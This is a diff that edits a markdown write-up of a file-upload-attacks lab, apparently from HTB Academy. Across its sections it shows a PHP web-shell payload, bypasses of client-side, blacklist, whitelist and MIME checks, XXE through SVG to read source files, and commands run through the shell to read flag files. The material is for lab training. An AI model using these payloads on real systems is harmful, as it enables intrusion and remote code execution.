@@ -59,46 +59,46 @@ This module delivers an exhaustive technical breakdown of file upload exploitati
 #### Technical Methodology & Exploit Execution:
 
 we will create php web-shell script file to be uploaded and executed.
-On the attacking pwnbox, lets create a file called 'webshell.php' , and in it we
+On the attacking pwnbox, let's create a file called 'webshell.php' , and in it we
 enter the payload:
 <?php system($_GET['cmd']); ?>
 
 
-Now that the payload is ready in the 'webshell.file' – lets enter the target
+Now that the payload is ready in the 'webshell.file' – let's enter the target
 server website in the browser URL:
 `http://<target-IP>:<target-port>`
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/file-upload-attacks/p001_01.jpg)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 ![Figure 1.2 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/file-upload-attacks/p001_02.jpg)
-*_Figure 1.2 — Lab execution and output verification (Page 1)_*
+*Figure 1.2 — Lab execution and output verification (Page 1)*
 
 
-Lets select the webshell.php file:
+Let's select the webshell.php file:
 
 And upload:
 
-File sucsessfully uploaded. Attempting to download the file will reveal to us:
+File successfully uploaded. Attempting to download the file will reveal to us:
 
 That the file is located in '/uploads/ path folder .
-Now lets to to the URL link:
+Now let's to to the URL link:
 `http://<target-IP>:<target-port>/uploads/webshell?cmd=hostname`
 
 
 The answer is the second word.
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/file-upload-attacks/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/file-upload-attacks/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.3 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/file-upload-attacks/p002_03.jpg)
-*_Figure 2.3 — Lab execution and output verification (Page 2)_*
+*Figure 2.3 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.4 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/file-upload-attacks/p002_04.jpg)
-*_Figure 2.4 — Lab execution and output verification (Page 2)_*
+*Figure 2.4 — Lab execution and output verification (Page 2)*
 
 
 ### Upload Exploitation
@@ -114,7 +114,7 @@ continuing from the previous section – we enter the URL:
 `http://<target-IP>:<target-port>/uploads/webshell.php?cmd=cat%20/flag.txt`
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/file-upload-attacks/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 
 ### Client-Side Validation
@@ -126,22 +126,22 @@ continuing from the previous section – we enter the URL:
 
 #### Technical Methodology & Exploit Execution:
 
-Method 1: lets enter the target server website in the browser:
+Method 1: let's enter the target server website in the browser:
 `http://<target-IP>:<target-port>`
 and attempt to upload the same webshell from previous sections:
 
 Only images are allowed.
-So lets identify the code section in the page source code, in developer tools
+So let's identify the code section in the page source code, in developer tools
 that does the client size validation, and disable it:
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/file-upload-attacks/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/file-upload-attacks/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
-That would be the if statement in the marked part. Lets remove it:
+That would be the if statement in the marked part. Let's remove it:
 
 now we try to upload the webshell again. We will have the confirmation on the
 developer tools (it will not be shown on the web page itself)
@@ -152,38 +152,38 @@ go to get the flag:
 
 
 Method 2: we will use burpsuite to avoid the browser validation all together.
-Lets open burpsuite, and go to the website from the burpsuite browser.
+Let's open burpsuite, and go to the website from the burpsuite browser.
 However in the browser, we will upload a legitimate image:
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/file-upload-attacks/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/file-upload-attacks/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/file-upload-attacks/p005_03.jpg)
-*_Figure 5.3 — Lab execution and output verification (Page 5)_*
+*Figure 5.3 — Lab execution and output verification (Page 5)*
 
 
 In the screenshot, we can see the filename 'bird.jpg' , content type is
-'image/jpeg', and the green part is the image content. Lets change all of those
+'image/jpeg', and the green part is the image content. Let's change all of those
 to our webshell – we replace the image content with our payload, and set the
 image name as 'webshell.php':
 
 And forward.
-Now the webshell.php should be uploaded on the servers. So lets set the
+Now the webshell.php should be uploaded on the servers. So let's set the
 interceptor off. And go again to the same URL path to retrieve the '/flag.txt' via
 the webshell:
 `http://<target-IP>:<target-port>/profile_images/webshell.php?cmd=cat /flag.txt`
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/file-upload-attacks/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/file-upload-attacks/p006_02.png)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.3 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/file-upload-attacks/p006_03.jpg)
-*_Figure 6.3 — Lab execution and output verification (Page 6)_*
+*Figure 6.3 — Lab execution and output verification (Page 6)*
 
 
 ### Blacklist Filters
@@ -220,10 +220,10 @@ chmod u+x automated_blacklist_checker.sh
 ```
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/file-upload-attacks/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/file-upload-attacks/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -234,33 +234,39 @@ dos2unix automated_blacklist_checker.sh
 Now the script is ready to run. But we do need wordlist first, we will use the
 'web-extensions.txt' wordlist, in the pwnbox it is located at
 '/usr/share/seclists/Discovery/Web-Content/web-extensions.txt'.
-Lets copy it to our current working directory:
+Let's copy it to our current working directory:
+
+```bash
 cp /usr/share/seclists/Discovery/Web-Content/web-extensions.txt web-extensions.txt
+```
 
 
 *note – the wordlist 'web-extensions.txt' is hardcoded in the script. *
 
 Now when both the script and wordlist are ready to run – we run:
+
+```bash
 ./automated_blacklist_checker.sh
+```
 
 
 The script found the extension '.phar' to be good for php execution. We will use
 that to upload our webshell.
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/file-upload-attacks/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/file-upload-attacks/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.3 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/file-upload-attacks/p008_03.jpg)
-*_Figure 8.3 — Lab execution and output verification (Page 8)_*
+*Figure 8.3 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.4 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/file-upload-attacks/p008_04.jpg)
-*_Figure 8.4 — Lab execution and output verification (Page 8)_*
+*Figure 8.4 — Lab execution and output verification (Page 8)*
 
 
-Now, lets use the burpsuite repeater to upload the webshell script:
+Now, let's use the burpsuite repeater to upload the webshell script:
 <?php system($_GET['cmd']); ?>
 As 'webshell.phar' to the server:
 
@@ -268,10 +274,10 @@ All we have to do now, is to go in the browser (normal or burpsuite) to
 `http://<target-IP>:<target-port>/profile_images/webshell.phar?cmd=cat /flag.txt`
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/file-upload-attacks/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/file-upload-attacks/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 
 ### Whitelist Filters
@@ -283,7 +289,7 @@ All we have to do now, is to go in the browser (normal or burpsuite) to
 
 #### Technical Methodology & Exploit Execution:
 
-First, lets see what happens when we attempt to upload the
+First, let's see what happens when we attempt to upload the
 'webshell.phar' from the previous question:
 
 'Only images are allowed' . The 'automated_blacklist_checker .sh' also won't find
@@ -300,7 +306,7 @@ and concatenate the following 4 extensions into it: '.png' , '.jpg', '.jpeg' , '
 The script will save the output in a file 'web-extensions-double.txt':
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/file-upload-attacks/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 
 ```bash
@@ -330,10 +336,10 @@ we will call this script 'double_ext_maker .sh'
 with the 'double_ext_maker.sh' . *
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/file-upload-attacks/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 
-Lets grant the script permissions, run it, and take a peek in the output file:
+Let's grant the script permissions, run it, and take a peek in the output file:
 ```bash
 chmod u+x double_ext_maker.sh;
 ./double_ext_maker.sh;
@@ -341,26 +347,26 @@ head -8 web-extensions-double.txt;
 ```
 
 
-Now that we have the general grasp of the double extensions list – lets modify
+Now that we have the general grasp of the double extensions list – let's modify
 the 'automated_blacklist_checker .sh' from previous section – to work with the
 new list instead of the original one:
 
 Now that the 'automated_blacklist_checker .sh' was modified to work with
-'web-extensions-double.txt' – lets run it:
+'web-extensions-double.txt' – let's run it:
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/file-upload-attacks/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/file-upload-attacks/p012_02.png)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/file-upload-attacks/p012_03.jpg)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 
 The modified script found 2 possible extensions which are php valid – the same
 '.phar' from the previous section, and '.phtml'.
-Lets try 2: '.phar .png' , and 'phtml.gif' – doing the same upload process as
+Let's try 2: '.phar .png' , and 'phtml.gif' – doing the same upload process as
 previous section:
 '.phar .png'
 
@@ -368,16 +374,16 @@ previous section:
 'phtml.gif':
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/file-upload-attacks/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/file-upload-attacks/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/file-upload-attacks/p013_03.jpg)
-*_Figure 13.3 — Lab execution and output verification (Page 13)_*
+*Figure 13.3 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.4 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/file-upload-attacks/p013_04.jpg)
-*_Figure 13.4 — Lab execution and output verification (Page 13)_*
+*Figure 13.4 — Lab execution and output verification (Page 13)*
 
 
 ### Type Filters
@@ -392,7 +398,7 @@ previous section:
 in this section the double extension list (or the original one) methods
 will not work. we need to improve our methods.
 
-Lets take a look again in a normal,valid image upload:
+Let's take a look again in a normal,valid image upload:
 
 There is the validation of file's name double extensions. But there is also the
 'Content-Type' parameter. And there is also the 'jpeg' magic value which
@@ -407,19 +413,19 @@ first we will reverse the extensions order: '.phar .png'  →  '.png.phar' . the
 one we add the 'gif' magic value – 'GIF8' before the php payload:
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/file-upload-attacks/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/file-upload-attacks/p014_02.png)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 
 →
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/file-upload-attacks/p015_01.png)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/file-upload-attacks/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 
 ### Limited File Uploads
@@ -441,10 +447,10 @@ We can use this website to convert any picture to svg picture.
 When done, we will intercept legitimate svg upload:
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/file-upload-attacks/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/file-upload-attacks/p016_02.png)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 
 *
@@ -464,18 +470,18 @@ We will replace the removed original image content, with this xml payload:
 And send:
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/file-upload-attacks/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/file-upload-attacks/p017_02.png)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.3 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/file-upload-attacks/p017_03.jpg)
-*_Figure 17.3 — Lab execution and output verification (Page 17)_*
+*Figure 17.3 — Lab execution and output verification (Page 17)*
 
 
 File successfully uploaded.
 
-Now, lets intercept the main page load request and response:
+Now, let's intercept the main page load request and response:
 `http://<target-IP>:<target-port>`
 
 
@@ -485,13 +491,13 @@ The flag will appear as the 'image content' (it will not be seen in the browser
 page, only in source code)
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/file-upload-attacks/p018_01.png)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/file-upload-attacks/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/file-upload-attacks/p018_03.jpg)
-*_Figure 18.3 — Lab execution and output verification (Page 18)_*
+*Figure 18.3 — Lab execution and output verification (Page 18)*
 
 
 > **Lab Question (Page 19)**: Try to read the source code of 'upload.php' to identify the uploads directory, and use its name as the answer. (write it exactly as found in the source, without quotes)
@@ -512,19 +518,19 @@ of the payload:
 
 *the reason we need to encode the resource file, is because the usual one
 doesn't do well with relative path (at least not for me). *
-And lets see the base64 content of the 'upload.txt' in the main page response:
+And let's see the base64 content of the 'upload.txt' in the main page response:
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/file-upload-attacks/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/file-upload-attacks/p019_02.jpg)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 
-Lets decode:
+Let's decode:
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/file-upload-attacks/p020_01.png)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 
 ### Capstone: Skills Assessment
@@ -536,25 +542,25 @@ Lets decode:
 
 #### Technical Methodology & Exploit Execution:
 
-first lets enter the URL:
+first let's enter the URL:
 `http://<target-IP>:<target-port>`
 in the burpsuite browser (interceptor off)
 
-This is some nice website.. lets go to 'Contact Us':
+This is some nice website.. let's go to 'Contact Us':
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/file-upload-attacks/p021_01.jpg)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/file-upload-attacks/p021_02.jpg)
-*_Figure 21.2 — Lab execution and output verification (Page 21)_*
+*Figure 21.2 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.3 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/file-upload-attacks/p021_03.png)
-*_Figure 21.3 — Lab execution and output verification (Page 21)_*
+*Figure 21.3 — Lab execution and output verification (Page 21)*
 
 
 As we can see – we have the options to fill a form which includes name, email,
 message, and the relevant for our purpose: image.
-Now, lets try to upload a random, valid image while setting the interceptor on,
+Now, let's try to upload a random, valid image while setting the interceptor on,
 and getting the request and response on the repeater:
 
 
@@ -564,21 +570,21 @@ representation of the png.
 We can also observe the png format – it has the magic value 'PNG' at the
 beginning, and 'END' (+other format parameters that are out of the scope of
 this writeup).
-Lets see what the upload looks like on the web page:
+Let's see what the upload looks like on the web page:
 
 Pay attention to NOT enter submit.
 
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/file-upload-attacks/p022_01.jpg)
-*_Figure 22.1 — Lab execution and output verification (Page 22)_*
+*Figure 22.1 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.2 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/file-upload-attacks/p022_02.jpg)
-*_Figure 22.2 — Lab execution and output verification (Page 22)_*
+*Figure 22.2 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.3 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/file-upload-attacks/p022_03.jpg)
-*_Figure 22.3 — Lab execution and output verification (Page 22)_*
+*Figure 22.3 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.4 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/file-upload-attacks/p022_04.jpg)
-*_Figure 22.4 — Lab execution and output verification (Page 22)_*
+*Figure 22.4 — Lab execution and output verification (Page 22)*
 
 
 If we try to upload invalid image – we will get the prompt 'Only images are
@@ -591,7 +597,7 @@ So, whatever image upload security mechanism, it will be at
 Taking a loog again at the request screenshot above (the valid screenshots) –
 we can see on the first screenshot, line 5 that the request is xml:
 
-So lets try to obtain
+So let's try to obtain
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -602,43 +608,43 @@ So lets try to obtain
 ```
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/file-upload-attacks/p023_01.png)
-*_Figure 23.1 — Lab execution and output verification (Page 23)_*
+*Figure 23.1 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.2 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/file-upload-attacks/p023_02.png)
-*_Figure 23.2 — Lab execution and output verification (Page 23)_*
+*Figure 23.2 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.3 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/file-upload-attacks/p023_03.png)
-*_Figure 23.3 — Lab execution and output verification (Page 23)_*
+*Figure 23.3 — Lab execution and output verification (Page 23)*
 
 
 We have on the response the base64 encoded 'upload.php'.
 
-Lets decode it:
+Let's decode it:
 
-Lets show the decoded php page more clear:
+Let's show the decoded php page more clear:
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/file-upload-attacks/p024_01.png)
-*_Figure 24.1 — Lab execution and output verification (Page 24)_*
+*Figure 24.1 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/file-upload-attacks/p024_02.png)
-*_Figure 24.2 — Lab execution and output verification (Page 24)_*
+*Figure 24.2 — Lab execution and output verification (Page 24)*
 
 
 Ok so what do we have – the file storage handler (lines 8-9), MIMEType handle
 (lines 12-13), blacklist format checker (lines 16-19), whitelist format checker
-(lines 22-25), MIMETypr format comparasion to ContentType (lines 28-33),
+(lines 22-25), MIMETypr format comparison to ContentType (lines 28-33),
 some size check and image upload.
 
 ![Figure 25.1 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/file-upload-attacks/p025_01.png)
-*_Figure 25.1 — Lab execution and output verification (Page 25)_*
+*Figure 25.1 — Lab execution and output verification (Page 25)*
 
 
-Lets start with the file storage handler – we can see it's a concatenation of
+Let's start with the file storage handler – we can see it's a concatenation of
 current date (format YYMMDD)_`<filename>`.png – meaning for the day of
 writing this writeup – September 14, 2024; and the original filename
 jonsnow.png – the file will be stored at stored at 'user_feedback_submissions'
 folder (line 5) under the name '240914_jonsnow.png'.
-Lets check this:
+Let's check this:
 `http://<target-IP>:<target-port>/contact/user_feedback_submissions/<current-date>_jonsnow.png`
 
 *Note: the `<current-date>` corresponds with the aforementioned date of today, which in this case is '240914'.*
@@ -646,7 +652,7 @@ Lets check this:
 Here is the image stored. Using this method we can get to the webshell we will
 upload.
 
-Now that the image storage mechanism is covered – lets move to the black list
+Now that the image storage mechanism is covered – let's move to the black list
 and white list format.
 Here is the blacklist regex format:
 .+\.ph(p|ps|tml)
@@ -656,7 +662,7 @@ or '&lt;non empty string>.phtml&lt;any string>' will be immediately ruled out. T
 rules out formats like php, phps, php2, php'x' (x is any number), phtml.
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/file-upload-attacks/p026_01.jpg)
-*_Figure 26.1 — Lab execution and output verification (Page 26)_*
+*Figure 26.1 — Lab execution and output verification (Page 26)*
 
 
 Attempting to use double extensions with those extensions will not work either
@@ -672,7 +678,7 @@ The extensions that will be accepted by the white list format are:
 
 If we combine the 2 lists together – we will notice that '`<filename>`.phar .png' –
 will both is whitelisted (as it ends with '.png'), and not blacklisted.
-We can use that format to upload outwebshell. Lets make a slight modification
+We can use that format to upload outwebshell. Let's make a slight modification
 to the 'jonsnow.png' upload request:
 
 There are several changes here: a. the uploaded filename now is
@@ -684,7 +690,7 @@ c. I removed large swathes of the png content to reduce space, it will make the
 page much more easier to read, of course I kept the header and footer.
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/file-upload-attacks/p027_01.png)
-*_Figure 27.1 — Lab execution and output verification (Page 27)_*
+*Figure 27.1 — Lab execution and output verification (Page 27)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -695,25 +701,25 @@ date>_jonsnow.phar.png?cmd=id
 
 Success! We got the 'id', the webshell works.
 
-Now lets enter the command 'ls /' to see what files are in the root ('/')
+Now let's enter the command 'ls /' to see what files are in the root ('/')
 directory:
 `http://<target-IP>:<target-port>/contact/user_feedback_submissions/<current-`
 date>_jonsnow.phar.png?cmd=ls /
 
 
-We can see the flag name there, lets get its content:
+We can see the flag name there, let's get its content:
 `http://<target-IP>:<target-port>/contact/user_feedback_submissions/<current-`
 date>_jonsnow.phar.png?cmd=cat%20/flag_2b8f1d2da162d8c44b369
 6a1dd8a91c9.txt
 
 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/file-upload-attacks/p028_01.jpg)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/file-upload-attacks/p028_02.jpg)
-*_Figure 28.2 — Lab execution and output verification (Page 28)_*
+*Figure 28.2 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.3 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/file-upload-attacks/p028_03.jpg)
-*_Figure 28.3 — Lab execution and output verification (Page 28)_*
+*Figure 28.3 — Lab execution and output verification (Page 28)*
 
 
 ---
